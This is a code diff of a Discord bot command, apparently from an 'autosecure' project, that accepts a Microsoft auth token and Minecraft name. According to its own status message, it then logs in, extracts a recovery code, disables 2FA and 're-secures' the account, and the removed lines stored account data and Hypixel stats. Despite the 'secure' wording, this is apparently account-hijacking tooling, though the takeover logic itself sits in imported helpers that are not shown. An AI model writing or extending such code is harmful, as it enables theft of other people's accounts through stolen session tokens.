@@ -1,22 +1,16 @@
-const secure = require('../../utils/secure/recodesecure.js');
-const listAccount = require("../../../autosecure/utils/accounts/listAccount.js");
-const { queryParams } = require("../../../db/database.js");
-const fetchStats = require("../../../autosecure/utils/hypixelapi/fetchStats.js");
-const statsembed = require("../../../autosecure/utils/stats/statsembed.js");
-const generateuid = require('../../utils/generateuid.js');
 const { ActionRowBuilder, ButtonBuilder, ButtonStyle } = require('discord.js');
-const insertaccount = require('../../../db/insertaccount.js');
-const getStats = require('../../utils/hypixelapi/getStats.js');
-const mcregex = require("../../.././autosecure/utils/utils/mcregex.js")
-const { failedembed } = require("../../../autosecure/utils/embeds/embedhandler.js");
+const generateuid = require('../../utils/generateuid');
+const mcregex = require('../../utils/utils/mcregex');
+const { queryParams } = require('../../../db/database');
+const { loadUserSecureSettings, secureViaExtractedRecovery } = require('../../utils/secure/otpRecoveryFlow');
 
 module.exports = {
     name: "authsecure",
     userOnly: true,
     callback: async (client, interaction) => {
-
+        const dbExec = client.queryParams || queryParams;
         const msauth = interaction.fields.getTextInputValue('msauth');
-        const mcign = interaction.components[1].components[0].value || null;
+        const mcign = interaction.components[1]?.components[0]?.value ? interaction.components[1].components[0].value.trim() : null;
 
         if (mcign && !mcregex(mcign)) {
             return interaction.reply({
@@ -24,43 +18,19 @@ module.exports = {
                 ephemeral: true
             });
         }
-
         if (!msauth || msauth.length < 1) {
             return interaction.reply({ content: `Invalid MSAUTH`, ephemeral: true });
         }
 
-        let settings = await client.queryParams(`SELECT * FROM secureconfig WHERE user_id=?`, [interaction.user.id]);
-        if (settings.length === 0) {
-            console.log(`[AUTH_SECURE] No settings found for user: ${interaction.user.id}. Auto-creating default settings...`);
-            await client.queryParams(`INSERT INTO secureconfig (user_id, domain) VALUES (?, ?)`, [interaction.user.id, 'Rotate (4 Domains)']);
-            settings = await client.queryParams(`SELECT * FROM secureconfig WHERE user_id=?`, [interaction.user.id]);
-        }
-        if (!settings || settings.length === 0) {
-            settings = [{
-                user_id: interaction.user.id,
-                auto_secure: 1,
-                change_ign: 0,
-                multiplayer: 1,
-                secureifnomc: 1,
-                checkban: 1,
-                domain: 'Rotate (4 Domains)'
-            }];
-        }
-        if (settings[0]?.domain && (settings[0].domain.includes('thapcamstore') || settings[0].domain.trim() === '')) {
-            client.queryParams(`UPDATE secureconfig SET domain = ? WHERE user_id = ?`, ['Rotate (4 Domains)', interaction.user.id]).catch(() => {});
-            settings[0].domain = 'Rotate (4 Domains)';
-        }
-        settings = settings[0];
+        const settings = await loadUserSecureSettings(dbExec, interaction.user.id);
 
         await interaction.deferReply({ ephemeral: true });
 
         const uid = await generateuid();
-
         const embed = {
-            title: 'This account is being automatically secured.',
+            title: 'Logged in — extracting recovery code, disabling 2FA & re-securing...',
             color: 0x808080
         };
-
         const components = [
             new ActionRowBuilder().addComponents(
                 new ButtonBuilder()
@@ -71,37 +41,27 @@ module.exports = {
         ];
 
         await interaction.editReply({ embeds: [embed], components });
-        await interaction.user.send({ embeds: [embed], components });
+        await interaction.user.send({ embeds: [embed], components }).catch(() => {});
 
         try {
-            const acc = await secure(msauth, settings, uid, mcign);
-
-
-                await insertaccount(acc, uid, interaction.user.id, settings.secureifnomc);
-
-
-                    const failedmsg = await failedembed(acc, uid);
-                    if (failedmsg.failed) {
-                        await interaction.followUp(failedmsg.failedmsg);
-                        await interaction.user.send(failedmsg.failedmsg);
-                        return;
-                    }
-
-            const accountmessage = await listAccount(acc, uid, client, interaction);
-            await interaction.user.send(accountmessage).catch(() => {});
-            await interaction.editReply(accountmessage).catch(() => {});
-
+            await secureViaExtractedRecovery({
+                client,
+                interaction,
+                host: msauth,
+                email: null,
+                mcign,
+                settings,
+                uid
+            });
         } catch (error) {
-            console.error(error);
-
+            console.error("[AUTH_SECURE] Error:", error);
             await interaction.editReply({
                 embeds: [{
                     title: `Error Securing Account`,
                     description: `An error occurred while securing your account.`,
                     color: 0xff0000
-                }],
-                ephemeral: true
-            });
+                }]
+            }).catch(() => {});
         }
     }
 };
